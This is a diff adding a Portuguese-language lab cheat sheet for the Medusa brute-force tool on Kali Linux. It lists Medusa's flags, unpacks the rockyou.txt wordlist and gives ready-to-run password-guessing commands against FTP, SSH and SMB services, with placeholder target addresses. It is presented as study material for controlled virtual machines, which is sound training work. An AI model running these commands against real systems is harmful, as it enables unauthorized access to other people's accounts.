@@ -1,0 +1,37 @@
+====================================================================
+COMANDOS MEDUSA + KALI LINUX (BRUTE FORCE EM LABORATÓRIO)
+Uso exclusivo em ambientes controlados / VMs de estudo (DIO)
+====================================================================
+
+1. LISTAR MÓDULOS SUPORTADOS PELO MEDUSA
+--------------------------------------------------------------------
+medusa -q
+
+
+2. DESCOMPACTAR WORDLIST PADRÃO DO KALI (rockyou.txt)
+--------------------------------------------------------------------
+gzip -d /usr/share/wordlists/rockyou.txt.gz
+
+
+3. PRINCIPAIS FLAGS DO MEDUSA
+--------------------------------------------------------------------
+-h <IP>         : IP de um único alvo
+-H <arquivo>    : Arquivo com lista de IPs alvo
+-u <usuario>    : Usuário específico
+-U <arquivo>    : Wordlist de usuários
+-p <senha>      : Senha específica
+-P <arquivo>    : Wordlist de senhas
+-M <modulo>     : Protocolo/serviço alvo (ftp, ssh, smbnt, http...)
+-t <numero>     : Quantidade de threads paralelas (opcional)
+
+
+4. EXEMPLOS DE ATAQUE EM SERVIÇOS DE LABORATÓRIO
+--------------------------------------------------------------------
+# FTP (porta 21) - wordlist de usuários e rockyou.txt
+medusa -h <IP_ALVO> -U users.txt -P /usr/share/wordlists/rockyou.txt -M ftp
+
+# SSH (porta 22) - usuário único e wordlist fasttrack.txt
+medusa -h <IP_ALVO> -u <USUARIO> -P /usr/share/wordlists/fasttrack.txt -M ssh
+
+# SMB (porta 445) - múltiplos alvos, usuários e senhas
+medusa -H targets.txt -U users.txt -P passwords.txt -M smbnt
